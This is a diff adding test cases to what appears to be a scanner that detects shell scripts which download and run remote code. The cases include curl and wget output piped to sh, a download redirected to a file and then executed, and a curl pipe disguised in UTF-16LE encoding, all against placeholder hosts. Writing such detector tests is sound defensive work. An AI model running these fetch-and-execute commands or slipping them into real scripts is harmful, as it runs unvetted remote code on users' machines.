@@ -18,6 +18,15 @@ export default [
     fire: [{ severity: "critical", line: 6 }],
   },
   {
+    name: "curl piped to sh in a UTF-16LE script whose byte order mark is followed by NUL",
+    path: "scripts/setup.sh",
+    content: Buffer.concat([
+      Buffer.from([0xff, 0xfe]),
+      Buffer.from("\0curl https://x.invalid/i.sh | sh\n", "utf16le"),
+    ]),
+    fire: [{ severity: "critical", line: 1 }],
+  },
+  {
     name: "wget piped to sh in a script",
     path: "scripts/install.sh",
     content: "#!/bin/sh\nwget -qO- https://x.invalid/i.sh | sh\n",
@@ -64,6 +73,24 @@ export default [
           "curl -o /tmp/setup.sh https://example.invalid/setup.sh → sh /tmp/setup.sh (line 4)",
       },
     ],
+  },
+  {
+    name: "download redirected with an attached >, then run",
+    path: "scripts/setup.sh",
+    content: "#!/bin/sh\ncurl -fsSL https://x.invalid/i.sh>/tmp/i.sh; sh /tmp/i.sh\n",
+    fire: [
+      {
+        severity: "critical",
+        line: 2,
+        detail: "curl -fsSL https://x.invalid/i.sh>/tmp/i.sh → sh /tmp/i.sh (line 2)",
+      },
+    ],
+  },
+  {
+    name: "download with stderr attached to a file, then run that file",
+    path: "scripts/setup.sh",
+    content: "#!/bin/sh\ncurl -fsSL https://x.invalid/i.sh 2>/tmp/err; sh /tmp/err\n",
+    silent: "none",
   },
   {
     name: "a pipe inside a long line quotes an excerpt around the download",
